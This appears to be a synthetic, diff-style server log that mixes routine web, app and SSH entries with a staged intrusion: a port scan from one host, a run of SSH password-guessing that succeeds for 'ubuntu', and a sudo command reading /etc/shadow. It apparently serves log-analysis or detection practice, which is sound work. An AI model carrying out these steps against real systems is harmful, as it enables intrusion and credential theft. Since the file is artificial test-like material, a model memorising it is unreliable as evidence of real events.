+192.0.2.29 - - [20/Dec/2026:15:23:52 +0530] "GET /index.html HTTP/1.1" 200 3100 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 15:27:48 INFO app: user_id=183 action=view_profile status=success
+192.0.2.13 - - [20/Dec/2026:15:30:20 +0530] "GET /index.html HTTP/1.1" 200 6945 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.34 - - [20/Dec/2026:15:32:40 +0530] "GET /about HTTP/1.1" 304 8299 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 15:33:50 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=21
+2026-12-20 15:33:51 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=22
+2026-12-20 15:33:52 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=23
+2026-12-20 15:33:53 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=25
+2026-12-20 15:33:54 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=80
+2026-12-20 15:33:55 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=110
+2026-12-20 15:33:56 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=139
+2026-12-20 15:33:57 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=443
+2026-12-20 15:33:58 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=445
+2026-12-20 15:33:59 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=3306
+2026-12-20 15:34:00 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=3389
+2026-12-20 15:34:01 WARN firewall: action=DROP src=203.0.113.120 dst=10.0.0.5 proto=TCP dport=8080
+192.0.2.72 - - [20/Dec/2026:15:38:48 +0530] "GET / HTTP/1.1" 304 6134 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.59 - - [20/Dec/2026:15:38:54 +0530] "GET /search?q=laptop HTTP/1.1" 404 520 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.14 - - [20/Dec/2026:15:40:51 +0530] "GET / HTTP/1.1" 200 3782 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.72 - - [20/Dec/2026:15:42:02 +0530] "GET /index.html HTTP/1.1" 200 5061 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.62 - - [20/Dec/2026:15:42:39 +0530] "GET /static/app.js HTTP/1.1" 200 1812 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.45 - - [20/Dec/2026:15:42:39 +0530] "GET / HTTP/1.1" 200 5664 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 15:44:21 srv01 sshd[3441]: Accepted publickey for deploy from 192.0.2.79 port 47366 ssh2
+192.0.2.38 - - [20/Dec/2026:15:44:22 +0530] "GET /index.html HTTP/1.1" 404 7811 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.61 - - [20/Dec/2026:15:47:57 +0530] "GET /products?id=12 HTTP/1.1" 200 2466 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 15:48:23 srv01 sshd[2625]: Accepted publickey for admin from 192.0.2.17 port 59976 ssh2
+Dec 20 15:50:25 srv01 sshd[3385]: Failed password for root from 203.0.113.45 port 51000 ssh2
+Dec 20 15:50:28 srv01 sshd[5000]: Failed password for admin from 203.0.113.45 port 51001 ssh2
+Dec 20 15:50:31 srv01 sshd[9702]: Failed password for test from 203.0.113.45 port 51002 ssh2
+Dec 20 15:50:34 srv01 sshd[7751]: Failed password for oracle from 203.0.113.45 port 51003 ssh2
+Dec 20 15:50:37 srv01 sshd[3950]: Failed password for ubuntu from 203.0.113.45 port 51004 ssh2
+Dec 20 15:50:40 srv01 sshd[3785]: Failed password for root from 203.0.113.45 port 51005 ssh2
+Dec 20 15:50:43 srv01 sshd[3868]: Failed password for admin from 203.0.113.45 port 51006 ssh2
+Dec 20 15:50:46 srv01 sshd[2293]: Failed password for test from 203.0.113.45 port 51007 ssh2
+Dec 20 15:50:49 srv01 sshd[7267]: Failed password for oracle from 203.0.113.45 port 51008 ssh2
+Dec 20 15:50:52 srv01 sshd[4945]: Failed password for ubuntu from 203.0.113.45 port 51009 ssh2
+Dec 20 15:50:55 srv01 sshd[9153]: Failed password for root from 203.0.113.45 port 51010 ssh2
+Dec 20 15:50:58 srv01 sshd[3344]: Failed password for admin from 203.0.113.45 port 51011 ssh2
+Dec 20 15:51:01 srv01 sshd[4804]: Failed password for test from 203.0.113.45 port 51012 ssh2
+Dec 20 15:51:04 srv01 sshd[8555]: Failed password for oracle from 203.0.113.45 port 51013 ssh2
+Dec 20 15:51:07 srv01 sshd[5161]: Failed password for ubuntu from 203.0.113.45 port 51014 ssh2
+Dec 20 15:51:10 srv01 sshd[8529]: Failed password for root from 203.0.113.45 port 51015 ssh2
+Dec 20 15:51:13 srv01 sshd[5183]: Failed password for admin from 203.0.113.45 port 51016 ssh2
+Dec 20 15:51:16 srv01 sshd[1153]: Failed password for test from 203.0.113.45 port 51017 ssh2
+Dec 20 15:51:19 srv01 sshd[8622]: Failed password for oracle from 203.0.113.45 port 51018 ssh2
+Dec 20 15:51:22 srv01 sshd[5712]: Failed password for ubuntu from 203.0.113.45 port 51019 ssh2
+Dec 20 15:51:25 srv01 sshd[9955]: Failed password for root from 203.0.113.45 port 51020 ssh2
+Dec 20 15:51:28 srv01 sshd[3588]: Failed password for admin from 203.0.113.45 port 51021 ssh2
+Dec 20 15:51:31 srv01 sshd[2210]: Failed password for test from 203.0.113.45 port 51022 ssh2
+Dec 20 15:51:34 srv01 sshd[8237]: Failed password for oracle from 203.0.113.45 port 51023 ssh2
+Dec 20 15:51:37 srv01 sshd[6661]: Failed password for ubuntu from 203.0.113.45 port 51024 ssh2
+Dec 20 15:51:42 srv01 sshd[5901]: Accepted password for ubuntu from 203.0.113.45 port 51099 ssh2
+Dec 20 15:52:22 srv01 sudo[7951]: ubuntu : TTY=pts/0 ; PWD=/home/ubuntu ; USER=root ; COMMAND=/bin/cat /etc/shadow
+192.0.2.44 - - [20/Dec/2026:15:55:45 +0530] "GET /products?id=12 HTTP/1.1" 200 1619 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 15:56:06 srv01 sshd[8700]: Accepted publickey for shasank from 192.0.2.72 port 42989 ssh2
+192.0.2.19 - - [20/Dec/2026:16:00:27 +0530] "GET /about HTTP/1.1" 200 4041 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 16:02:49 srv01 sshd[9998]: Accepted publickey for deploy from 192.0.2.36 port 48750 ssh2
+192.0.2.74 - - [20/Dec/2026:16:03:24 +0530] "GET /static/app.js HTTP/1.1" 404 7505 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 16:15:55 srv01 sshd[4241]: Accepted publickey for deploy from 192.0.2.39 port 48668 ssh2
+192.0.2.29 - - [20/Dec/2026:16:22:09 +0530] "GET /static/app.js HTTP/1.1" 200 8748 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.33 - - [20/Dec/2026:16:24:17 +0530] "GET / HTTP/1.1" 200 6411 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.58 - - [20/Dec/2026:16:24:54 +0530] "GET /products?id=12 HTTP/1.1" 404 3798 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.66 - - [20/Dec/2026:16:27:53 +0530] "GET /static/app.js HTTP/1.1" 200 8575 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.42 - - [20/Dec/2026:16:27:56 +0530] "GET /search?q=laptop HTTP/1.1" 200 2949 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.26 - - [20/Dec/2026:16:30:30 +0530] "POST /api/login HTTP/1.1" 404 641 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 16:31:56 srv01 sshd[5460]: Accepted publickey for shasank from 192.0.2.48 port 53189 ssh2
+Dec 20 16:35:47 srv01 sshd[3369]: Accepted publickey for deploy from 192.0.2.68 port 58063 ssh2
+2026-12-20 16:36:36 INFO app: user_id=190 action=logout status=success
+192.0.2.31 - - [20/Dec/2026:16:36:50 +0530] "GET /about HTTP/1.1" 200 4849 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.80 - - [20/Dec/2026:16:36:55 +0530] "POST /api/login HTTP/1.1" 200 7171 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.37 - - [20/Dec/2026:16:52:32 +0530] "GET /products?id=12 HTTP/1.1" 200 5776 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 16:52:58 INFO app: user_id=169 action=view_profile status=success
+192.0.2.38 - - [20/Dec/2026:16:53:16 +0530] "GET /products?id=12 HTTP/1.1" 304 8156 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.42 - - [20/Dec/2026:16:53:36 +0530] "GET /search?q=laptop HTTP/1.1" 200 1712 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 16:54:49 INFO app: user_id=119 action=logout status=success
+Dec 20 17:06:38 srv01 sshd[2317]: Accepted publickey for shasank from 192.0.2.73 port 54344 ssh2
+192.0.2.77 - - [20/Dec/2026:17:09:14 +0530] "GET /index.html HTTP/1.1" 200 8520 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 17:15:08 INFO app: user_id=195 action=view_profile status=success
+192.0.2.73 - - [20/Dec/2026:17:16:32 +0530] "GET / HTTP/1.1" 200 1996 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.40 - - [20/Dec/2026:17:21:35 +0530] "GET /products?id=12 HTTP/1.1" 304 3710 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 17:22:04 srv01 sshd[7770]: Accepted publickey for deploy from 192.0.2.79 port 55138 ssh2
+192.0.2.52 - - [20/Dec/2026:17:23:00 +0530] "GET / HTTP/1.1" 200 5285 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+Dec 20 17:26:50 srv01 sshd[3973]: Accepted publickey for shasank from 192.0.2.66 port 49114 ssh2
+Dec 20 17:30:47 srv01 sshd[5871]: Accepted publickey for admin from 192.0.2.67 port 54507 ssh2
+192.0.2.11 - - [20/Dec/2026:17:37:44 +0530] "GET /about HTTP/1.1" 404 5105 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.26 - - [20/Dec/2026:17:41:51 +0530] "GET /index.html HTTP/1.1" 304 2905 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.52 - - [20/Dec/2026:17:45:41 +0530] "GET / HTTP/1.1" 200 4479 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.44 - - [20/Dec/2026:17:46:30 +0530] "GET /search?q=laptop HTTP/1.1" 200 2027 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+2026-12-20 17:48:16 INFO app: user_id=161 action=logout status=success
+192.0.2.26 - - [20/Dec/2026:17:48:59 +0530] "GET /about HTTP/1.1" 404 7944 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.69 - - [20/Dec/2026:17:52:40 +0530] "GET /static/app.js HTTP/1.1" 200 3588 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+192.0.2.63 - - [20/Dec/2026:17:55:13 +0530] "GET /index.html HTTP/1.1" 304 4757 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
